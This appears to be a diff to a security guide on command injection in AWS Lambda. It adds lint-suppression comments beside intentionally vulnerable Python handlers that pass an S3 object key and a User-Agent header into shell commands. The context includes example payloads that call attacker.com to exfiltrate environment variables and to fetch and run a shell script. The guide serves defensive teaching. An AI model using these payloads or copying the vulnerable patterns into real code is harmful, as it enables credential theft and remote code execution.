@@ -155,6 +155,7 @@ Analyze event sources for injection payloads that exploit how Lambda processes t
       bucket = event['Records'][0]['s3']['bucket']['name']
       key = event['Records'][0]['s3']['object']['key']
       # VULNERABLE: key is attacker-controlled
+      # no-tmp: ok - intentionally vulnerable Lambda example uses its actual runtime directory
       os.system(f"aws s3 cp s3://{bucket}/{key} /tmp/file")
   ```
   Attack: Upload an object with key `; curl http://attacker.com/exfil?data=$(env)` to inject a command through the S3 event.
@@ -175,6 +176,7 @@ Analyze event sources for injection payloads that exploit how Lambda processes t
   def handler(event, context):
       user_agent = event['headers']['User-Agent']
       # VULNERABLE: header value used in shell command
+      # no-tmp: ok - intentionally vulnerable Lambda example uses its actual runtime directory
       subprocess.run(f"echo {user_agent} >> /tmp/access.log", shell=True)
   ```
 
@@ -475,6 +477,7 @@ Deploy runtime protection controls to prevent injection at execution time:
 **Attack Vector**: Upload S3 object with key containing shell metacharacters
 **Proof of Concept**:
   Object key: `; curl http://attacker.com/shell.sh | bash`
+  # no-tmp: ok - literal sample vulnerable command output
   Results in: os.system("convert /tmp/; curl http://attacker.com/shell.sh | bash")
 **Remediation**: Replace os.system() with subprocess.run() with shell=False
   and validate the S3 key against an allowlist pattern.
